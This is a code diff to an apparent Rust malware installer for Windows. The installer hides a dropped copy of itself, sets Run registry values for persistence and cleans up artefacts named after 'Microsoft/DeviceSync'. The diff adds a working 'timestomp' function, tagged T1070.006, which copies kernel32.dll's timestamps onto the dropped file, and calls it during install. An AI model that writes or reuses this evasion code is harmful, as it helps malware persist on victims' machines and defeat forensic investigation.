@@ -5,8 +5,12 @@ use std::path::{Path, PathBuf};
 use std::time::Duration;
 
 use windows::core::PCWSTR;
-use windows::Win32::Foundation::HANDLE;
-use windows::Win32::Storage::FileSystem::{SetFileAttributesW, FILE_ATTRIBUTE_HIDDEN};
+use windows::Win32::Foundation::{CloseHandle, FILETIME, HANDLE};
+use windows::Win32::Storage::FileSystem::{
+    CreateFileW, GetFileTime, SetFileAttributesW, SetFileTime, FILE_ATTRIBUTE_HIDDEN,
+    FILE_ATTRIBUTE_NORMAL, FILE_READ_ATTRIBUTES, FILE_SHARE_READ, FILE_SHARE_WRITE,
+    FILE_WRITE_ATTRIBUTES, OPEN_EXISTING,
+};
 use windows::Win32::System::Registry::{
     RegCloseKey, RegCreateKeyExW, RegDeleteValueW, RegOpenKeyExW, RegQueryValueExW, RegSetValueExW,
     HKEY, HKEY_CURRENT_USER, KEY_QUERY_VALUE, KEY_SET_VALUE, REG_OPTION_NON_VOLATILE, REG_SZ,
@@ -131,6 +135,42 @@ fn delete_run_value(name: &str) {
     }
 }
 
+/// Give the dropped copy the timestamps of a signed system image (T1070.006).
+fn timestomp(target: &Path) {
+    unsafe {
+        let root = std::env::var("SystemRoot").unwrap_or_else(|_| "C:\\Windows".into());
+        let src = wide(&format!("{root}\\System32\\kernel32.dll"));
+        let Ok(sh) = CreateFileW(
+            PCWSTR(src.as_ptr()),
+            FILE_READ_ATTRIBUTES.0,
+            FILE_SHARE_READ | FILE_SHARE_WRITE,
+            None,
+            OPEN_EXISTING,
+            FILE_ATTRIBUTE_NORMAL,
+            None,
+        ) else {
+            return;
+        };
+        let (mut c, mut a, mut w) = (FILETIME::default(), FILETIME::default(), FILETIME::default());
+        if GetFileTime(sh, Some(&mut c), Some(&mut a), Some(&mut w)).is_ok() {
+            let t = wide(&target.display().to_string());
+            if let Ok(th) = CreateFileW(
+                PCWSTR(t.as_ptr()),
+                FILE_WRITE_ATTRIBUTES.0,
+                FILE_SHARE_READ | FILE_SHARE_WRITE,
+                None,
+                OPEN_EXISTING,
+                FILE_ATTRIBUTE_NORMAL,
+                None,
+            ) {
+                let _ = SetFileTime(th, Some(&c), Some(&a), Some(&w));
+                let _ = CloseHandle(th);
+            }
+        }
+        let _ = CloseHandle(sh);
+    }
+}
+
 fn legacy_cleanup() {
     // Run value, Startup shortcut and task from the Microsoft/DeviceSync era.
     delete_run_value(LEGACY_RUN);
@@ -187,6 +227,7 @@ pub fn install() -> Option<Installed> {
                 }
             }
             copied = true;
+            timestomp(&t);
         }
     }
     unsafe {
